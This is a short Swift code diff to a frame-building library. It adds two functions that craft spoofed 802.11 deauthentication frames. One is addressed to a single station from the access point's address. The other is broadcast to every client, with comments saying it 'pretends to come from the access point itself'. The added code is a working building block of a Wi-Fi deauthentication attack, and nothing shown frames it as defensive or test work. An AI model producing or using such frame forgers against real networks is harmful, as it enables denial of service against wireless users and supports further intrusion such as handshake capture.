@@ -96,4 +96,16 @@ public enum Frames {
     public static func deauthentication(src: [UInt8], bssid: [UInt8], reason: UInt16 = 3) -> [UInt8] {
         mgmtHeader(subtype: 12, a1: bssid, a2: src, a3: bssid) + [UInt8(reason & 0xff), UInt8(reason >> 8)]
     }
+
+    /// Deauthentication addressed to one station but sent from the access point's own address.
+    public static func deauthentication(to dst: [UInt8], src bssid: [UInt8], reason: UInt16 = 7) -> [UInt8] {
+        mgmtHeader(subtype: 12, a1: dst, a2: bssid, a3: bssid) + [UInt8(reason & 0xff), UInt8(reason >> 8)]
+    }
+
+    /// Deauthentication that pretends to come from the access point itself and is addressed to every client
+    /// at once, so no client has to be known in advance.
+    public static func broadcastDeauthentication(bssid: [UInt8], reason: UInt16 = 7) -> [UInt8] {
+        mgmtHeader(subtype: 12, a1: [0xff, 0xff, 0xff, 0xff, 0xff, 0xff], a2: bssid, a3: bssid)
+            + [UInt8(reason & 0xff), UInt8(reason >> 8)]
+    }
 }
